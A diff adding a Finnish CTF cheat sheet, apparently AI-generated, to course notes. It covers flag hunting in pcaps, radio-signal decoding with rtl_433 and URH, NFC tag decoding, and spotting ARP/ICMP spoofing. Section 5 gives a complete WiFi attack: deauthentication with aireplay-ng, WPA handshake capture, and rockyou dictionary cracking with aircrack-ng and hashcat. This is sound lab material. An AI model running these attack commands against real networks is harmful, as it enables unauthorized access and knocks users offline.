@@ -287,6 +287,432 @@ wlan.bssid == <mac>
 ---
 
 
+
+
+
+
+
+
+## Claude:n tekemä CTF -pohjainen listaus lisä
+
+
+---
+
+## 1. Siepatun liikenteen analyysi (Wireshark)
+
+### 1.1 Perustarkistukset ensin
+
+Avaa tallenne:
+```bash
+wireshark tallenne.pcap
+```
+
+Yleiskuva ennen mitään muuta:
+- Yläpalkki: **Statistics > Protocol Hierarchy** — näet mitä protokollia tallenteessa on.
+- Yläpalkki: **Statistics > Conversations** — ketkä puhuvat kenelle.
+- Yläpalkki: **Statistics > Endpoints** — kaikki IP/MAC-osoitteet.
+
+### 1.2 Hae selväkielinen data
+
+Kirjoita Wiresharkin suodatinkenttään (ylhäällä, kynän kuvan vieressä), paina Enter:
+```
+ftp or ftp-data or telnet or http
+```
+
+Jos löytyy tiedostosiirtoja: **File > Export Objects > HTTP** (tai FTP) → valitse tiedosto → **Save**. Tallennu kansio kysytään, valitse mikä tahansa, esim. työpöytä.
+
+### 1.3 Jos kaikki on salattua (TLS/QUIC)
+
+Suodattimet:
+```
+dns.flags.response == 0
+```
+```
+tls.handshake.extensions_server_name
+```
+
+### 1.4 Koko keskustelu kerralla luettavaksi
+
+1. Klikkaa hiiren oikealla mitä tahansa TCP/HTTP-pakettia.
+2. Valitse **Follow > TCP Stream** (tai HTTP Stream).
+3. Uusi ikkuna näyttää koko keskustelun tekstinä.
+
+### 1.5 Nopea tekstihaku koko tiedostosta (terminaalissa)
+
+Avaa terminaali. Siirry kansioon jossa pcap on, esim.:
+```bash
+cd ~/Downloads
+```
+Aja:
+```bash
+strings tallenne.pcap | grep -i flag
+```
+Tämä tulostaa suoraan rivit, joissa lukee "flag" (isot/pienet kirjaimet ei väliä `-i`).
+
+Hex-muotoisen "flag"-sanan haku (jos data on hexinä eikä suorana tekstinä):
+```bash
+tshark -r tallenne.pcap -T fields -e data.data | grep -i "666c6167"
+```
+(`666c6167` = sana "flag" hexinä)
+
+### 1.6 Muut tavat
+
+**ICMP-paketin data-kenttä:**
+1. Suodatin: `icmp`
+2. Klikkaa yksi paketti.
+3. Alapaneelissa laajenna **"Internet Control Message Protocol"** ja katso **Data**-rivi.
+4. Oikealla hex-paneelissa (View > Show Packet Bytes jos ei näy) näet raa'an datan — lue se tavallisena tekstinä tai ASCII:na.
+
+**DNS-kyselyn nimikenttä:**
+1. Suodatin: `dns`
+2. Katso **Queries > Name**-kenttä jokaisessa kyselyssä — jos nimi näyttää oudolta/pitkältä merkkijonolta tavallisen domainin sijaan, se voi olla koodattua dataa.
+
+**Pakettien kommentit:**
+1. Yläpalkki: **Statistics > Capture File Properties** — katso onko koko tiedostoon lisätty kommentti.
+2. Yksittäisen paketin kommentti: klikkaa paketti hiiren oikealla → **Edit or Add Packet Comment**.
+
+---
+
+## 2. Radiosignaalit: rtl_433 ja URH
+
+### 2.1 rtl_433 — ensimmäinen yritys
+
+Avaa terminaali, siirry kansioon jossa signaalitiedosto on:
+```bash
+cd ~/Downloads
+```
+Aja suoraan:
+```bash
+rtl_433 -r tallenne.cu8
+```
+
+**Jos tulee virhe tai ei tunnista mitään**, tarkista tiedoston nimestä sample rate (esim. `2MSps` = 2M) ja taajuus (esim. `433_92MHz`), anna ne käsin:
+```bash
+rtl_433 tallenne.cs8 -s 2M -f 433.92M
+```
+
+### 2.2 Tiedostopäätteen muunto (jos tiedosto on `.complex16s`)
+
+```bash
+cp tallenne.complex16s tallenne.cs8
+```
+Tämä vain kopioi tiedoston uudella nimellä (sama data, rtl_433 vaatii tunnistettavan päätteen).
+
+### 2.3 URH — jos rtl_433 ei tunnista mitään
+
+Avaa terminaali, aja:
+```bash
+urh
+```
+Ohjelman GUI aukeaa.
+
+1. **File > Open** → valitse signaalitiedosto.
+2. Jos ohjelma kysyy sample rate -arvoa, anna sama arvo mikä oli tiedoston nimessä (esim. `2000000` jos nimessä lukee 2MSps).
+3. Yläreunan välilehdistä valitse **"Analysis"** (joskus nimetty myös "Demodulated View").
+4. Jos bittijono näyttää kohinalta, kokeile yläpalkin **"Autodetect"**-nappia ennen manuaalista säätöä.
+5. Kun bitit näyttävät selkeältä toistuvalta kuviolta (ei satunnaiselta), siirry seuraavaan vaiheeseen (2.4).
+
+### 2.4 Bittijonon muunto ASCII-tekstiksi — TÄYSI ESIMERKKI
+
+Oletetaan että sait URH:sta/rtl_433:sta tämän bittijonon (kopioi se talteen, esim. Muistioon):
+```
+0110011001101100011000010110011101111011011100100110011001011111001100010011001100110011011101111101
+```
+
+**Vaihe 1 — Avaa teksti­editori** (esim. nano-tekstieditori terminaalissa):
+```bash
+nano bitit.txt
+```
+Liitä bittijono tiedostoon (ei välilyöntejä, kaikki yhdellä rivillä). Tallenna: paina `Ctrl+O`, sitten `Enter`, sulje: `Ctrl+X`.
+
+**Vaihe 2 — Kirjoita Python-skripti, joka muuntaa bitit tekstiksi**
+
+Avaa uusi tiedosto:
+```bash
+nano muunna.py
+```
+Kirjoita tiedostoon TÄSMÄLLEEN tämä (korvaa itse bittijono tarvittaessa omallasi, tai jätä se lukemaan `bitit.txt`-tiedostosta):
+```python
+with open("bitit.txt") as f:
+    bits = f.read().strip()
+
+tavut = [bits[i:i+8] for i in range(0, len(bits), 8)]
+flagi = "".join(chr(int(tavu, 2)) for tavu in tavut)
+print(flagi)
+```
+Tallenna: `Ctrl+O`, `Enter`, sulje: `Ctrl+X`.
+
+**Vaihe 3 — Aja skripti**
+
+Varmista että olet samassa kansiossa jossa `bitit.txt` ja `muunna.py` ovat (esim. `~/Downloads`), sitten:
+```bash
+python3 muunna.py
+```
+Tuloste näkyy suoraan terminaalissa, esim:
+```
+flag{rf_1337}
+```
+
+### 2.5 Toinen tapa, jos eka ei toimi:
+
+**Korjaus A: bittijärjestys väärinpäin**
+
+Muokkaa `muunna.py`-tiedostoa (`nano muunna.py`), lisää `[::-1]` kääntämään jokainen tavu:
+```python
+with open("bitit.txt") as f:
+    bits = f.read().strip()
+
+tavut = [bits[i:i+8] for i in range(0, len(bits), 8)]
+flagi = "".join(chr(int(tavu[::-1], 2)) for tavu in tavut)
+print(flagi)
+```
+Aja uudelleen: `python3 muunna.py`
+
+**Korjaus B: CyberChef (ei vaadi terminaalia)**
+
+1. Avaa selaimella CyberChef (gchq.github.io/CyberChef/).
+2. Vasemmasta Operations-listasta hae ja raahaa "From Binary" keskelle (Recipe-alueelle).
+3. Liitä bittijono yläoikealle Input-kenttään.
+4. Tulos näkyy automaattisesti Output-kentässä.
+5. Jos tulos on roskaa, raahaa "Reverse" ennen "From Binary" -operaatiota ja kokeile uudelleen.
+
+### 2.6 rtl_433:n numerokentän purku hexiksi (jos flag on esim. `id`-kentässä)
+
+Jos saat rtl_433:lta tulosteen jossa on epäilyttävä numero, esim. `"id":1718579058`:
+
+Avaa terminaali, aja suoraan (ei tarvitse tiedostoa):
+```bash
+python3 -c "print(hex(1718579058))"
+```
+Tuloste on hex-muotoinen numero, esim. `0x666c6167`. Jaa se kahden merkin pareihin alusta lukien ja tarkista CyberChefin "From Hex" -operaatiolla, tai avaa `nano hex.py` ja kirjoita:
+```python
+numero = 1718579058
+hex_arvo = hex(numero)[2:]   # poistaa "0x"-alun
+tavut = [hex_arvo[i:i+2] for i in range(0, len(hex_arvo), 2)]
+teksti = "".join(chr(int(t, 16)) for t in tavut)
+print(teksti)
+```
+Aja: `python3 hex.py`
+
+### 2.7 URH:n edistyneemmät toiminnot 
+
+1. **Autodetect-nappi** Signal View -näkymässä — yrittää arvata modulaation ja bittikeston automaattisesti.
+2. **Analysis-välilehti** — ryhmittelee viestit automaattisesti lähettäjittäin ("Participants") ja ehdottaa kenttätyyppejä (length, address, checksum).
+3. **CRC-tunnistustyökalu** (Analysis-välilehden sisällä) — kokeilee automaattisesti eri tarkistussummatyyppejä (CRC-8, CRC-16 jne.) ja kertoo mikä täsmää.
+4. **Simulator-välilehti** — protokollan tilakoneen rakennukseen, jos tehtävä vaatii kysely-vastaus-tyyppisen vuorovaikutuksen.
+5. **Fuzzing-välilehti** — yhden kentän arvojen systemaattiseen läpikäyntiin ja uudelleenlähetykseen (Generator-tab).
+
+Käytännön järjestys: avaa signaali → paina **Autodetect** → siirry **Analysis**-tabiin → katso ehdottaako se kenttiä/tarkistussummia automaattisesti ennen kuin alat tekemään mitään käsin.
+
+---
+
+## 3. NFC / RFID (Samsung-puhelin + writable-tagit)
+
+### 3.1 Perusluku
+
+1. Asenna/avaa **NFC Tools** -sovellus Samsung-puhelimessa (jos ei asennettuna: Play Store → hae "NFC Tools" → Asenna).
+2. Avaa sovellus, valitse **Read**-välilehti (yleensä alhaalla).
+3. Aseta puhelimen takaosa (NFC-anturi, yleensä yläosassa) tagin päälle ja pidä paikallaan ~1-2 sekuntia.
+4. Tulos ilmestyy ruudulle — selaa **kaikki** listatut tietueet (recordit), ei vain ensimmäistä.
+
+### 3.2 Jos teksti näyttää koodatulta (base64)
+
+Esimerkki: tagilta luet `ZmxhZ3t0ZXN0fQ==`.
+
+Avaa terminaali (jos käytössä tietokone) ja aja:
+```bash
+echo "ZmxhZ3t0ZXN0fQ==" | base64 -d
+```
+Tuloste: `flag{test}`
+
+Jos vain puhelin käytössä (ei terminaalia): käytä selaimen kautta CyberChef-sivustoa, liitä teksti Input-kenttään, raahaa "From Base64" Recipe-alueelle.
+
+### 3.3 Jos data on hexinä (MIME-record / raakadata)
+
+Esimerkki: luet hex-jonon `666c61677b746573747d`.
+
+Terminaalissa:
+```bash
+python3 -c "print(bytes.fromhex('666c61677b746573747d').decode())"
+```
+Tuloste: `flag{test}`
+
+### 3.4 Useampi tagi
+
+Kerää kaikki tagit ensin talteen (lue jokainen, kirjoita muistiin sen sisältö ja mahdollinen numerointi/UID), ja kokoa flagi vasta kun kaikki palat on luettu — järjestys ei välttämättä ole ilmeinen pelkästä fyysisestä sijainnista.
+
+---
+
+## 4. MITM / ARP-myrkytys / ICMP Spoofing / TCP Hijacking — tunnistus pcapista
+
+### 4.1 ARP-myrkytyksen merkit
+
+Wireshark-suodatin:
+```
+arp.duplicate-address-detected
+```
+Tarkista myös: **Statistics > Endpoints** → vertaa näkyykö sama IP-osoite kahdella eri MAC-osoitteella.
+
+### 4.2 ICMP Spoofing -merkit
+
+Suodatin:
+```
+icmp.type == 8 or icmp.type == 0
+```
+Klikkaa muutama paketti samasta väitetystä lähde-IP:stä ja vertaa **TTL**-kenttää (laajenna "Internet Protocol Version 4" -osio alapaneelissa) — jos TTL vaihtelee samalta IP:ltä, kyse on todennäköisesti väärennöksestä.
+
+### 4.3 TCP Session Hijacking -merkit
+
+Suodattimet:
+```
+tcp.analysis.retransmission
+```
+```
+tcp.flags.reset == 1
+```
+Klikkaa hiiren oikealla TCP-pakettia → **Follow > TCP Stream** → katso kohta jossa keskustelu muuttuu oudoksi tai "vaihtaa puhujaa".
+
+### 4.4 Nopea flagin haku näistä pcapeista
+
+Terminaalissa, samassa kansiossa missä pcap on:
+```bash
+strings tallenne.pcap | grep -i flag
+```
+Jos ei löydy, kokeile hex-haku:
+```bash
+tshark -r tallenne.pcap -T fields -e data.data | grep -i "666c6167"
+```
+
+Todennäköisimmät flagin sijainnit: väärennetyn palvelimen (esim. feikki SSH/HTTP) lähettämä vastaus/banneri, ICMP-paketin data-kenttä, tai hijackatun TCP-istunnon sisällä lähetetty väärennetty viesti (löytyy Follow TCP Stream -näkymästä).
+
+---
+
+## 5. WiFi-murto (airmon-ng, airodump-ng, aircrack-ng)
+
+Suorita kaikki komennot terminaalissa, `sudo`-komennot kysyvät salasanan — kirjoita se ja paina Enter (salasana ei näy kirjoitettaessa, se on normaalia).
+
+### 5.1 Monitor mode käyttöön
+
+```bash
+sudo airmon-ng check kill
+```
+```bash
+sudo airmon-ng start wlan0
+```
+Tarkista että toimi:
+```bash
+iwconfig
+```
+Pitäisi näkyä liitäntä nimeltä `wlan0mon` ja teksti `Mode:Monitor`.
+
+### 5.2 Kohdeverkon etsintä
+
+```bash
+sudo airodump-ng wlan0mon
+```
+Odota kunnes näet kohdeverkon listassa. Kirjoita paperille/muistioon ylös:
+- **BSSID** (muotoa `AA:BB:CC:DD:EE:FF`)
+- **CH** (kanavanumero, esim. 6)
+
+Pysäytä tämä komento painamalla `Ctrl+C`.
+
+### 5.3 Handshaken kaappaus
+
+Luo ensin kansio johon tallennat kaappauksen:
+```bash
+mkdir ~/wifi-crack
+```
+Aja (korvaa `<BSSID>` ja `<kanava>` edellisessä vaiheessa ylös kirjoittamillasi arvoilla):
+```bash
+sudo airodump-ng wlan0mon --bssid <BSSID> -c <kanava> -w ~/wifi-crack/handshake
+```
+Jätä tämä ikkuna auki ja pyörimään.
+
+### 5.4 Pakota handshake (uusi terminaali-ikkuna)
+
+Avaa **uusi** terminaali-ikkuna (älä sulje edellistä!). Aja:
+```bash
+sudo aireplay-ng --deauth 10 -a <BSSID> wlan0mon
+```
+Odota ~10-20 sekuntia, katso edellistä ikkunaa (5.3) — oikeassa yläkulmassa pitäisi ilmestyä teksti `WPA handshake: <BSSID>`.
+
+### 5.5 Tarkista handshake tallentui
+
+```bash
+aircrack-ng ~/wifi-crack/handshake-01.cap
+```
+Jos tuloste sanoo "1 handshake", jatka seuraavaan.
+
+### 5.6 Murra salasana
+
+```bash
+aircrack-ng -w /usr/share/wordlists/rockyou.txt -b <BSSID> ~/wifi-crack/handshake-01.cap
+```
+Jos sanalistaa ei löydy tuosta polusta, etsi se:
+```bash
+locate rockyou.txt
+```
+ja käytä löytynyttä polkua.
+
+Odota — tämä voi kestää. Kun salasana löytyy, se tulostetaan suoraan ruudulle kohdassa "KEY FOUND!".
+
+### 5.7 Vaihtoehtoinen, nopeampi murto (hashcat)
+
+```bash
+hcxpcapngtool -o ~/wifi-crack/handshake.hc22000 ~/wifi-crack/handshake-01.cap
+```
+```bash
+hashcat -m 22000 ~/wifi-crack/handshake.hc22000 /usr/share/wordlists/rockyou.txt
+```
+
+### 5.8 Piilotetun SSID:n paljastus
+
+```bash
+sudo mdk4 wlan0mon p -t <BSSID> -f /usr/share/wordlists/rockyou.txt
+```
+SSID ilmestyy ruudulle kun oikea nimi löytyy listalta.
+
+### 5.9 Lopuksi — palauta normaalitila
+
+```bash
+sudo airmon-ng stop wlan0mon
+```
+```bash
+sudo service NetworkManager restart
+```
+
+---
+
+## 6. Pikareferenssi: kaikki flagin sijaintivaihtoehdot yhdellä silmäyksellä
+
+| Aihe | Todennäköisin flagin muoto |
+|---|---|
+| Wireshark-pcap | Selväkielinen teksti HTTP/FTP:ssä, tai ASCII ICMP/DNS-kentässä |
+| rtl_433 | Koodattu numerokenttä (`id`), muunna hexiksi → ASCII |
+| URH | Bittijono → tavut → ASCII, tarkista bittijärjestys jos roskaa |
+| NFC/RFID | Suora teksti, base64, tai hex tagin sisällä |
+| MITM/hijack-pcap | Väärennetyn palvelimen vastaus tai kaapatun istunnon sisältö |
+| WiFi-murto | Itse WiFi-salasana, tai verkon takana oleva palvelu |
+
+**Yleispätevä ensimmäinen komento minkä tahansa tiedoston kanssa:**
+```bash
+strings tiedosto | grep -i flag
+```
+
+
+
+
+
+
+
+
+
+
+
+
+
+
+
 ## a) Analysoi signaali.
 
 Minulla ei ollut tehtävän teko hetkellä saatavilla pahemmin mitään signaaleja nopeasti, joten suuntasin ````wiki.wireshark.org```` -sivustolle ja sieltä etsin harjoitus käyttöön olevan WiFi-signaalin analysoitavaksi. Valintani oli ````wpa-Induction.pcap````. Latasin sen sivustolta koneelleni.
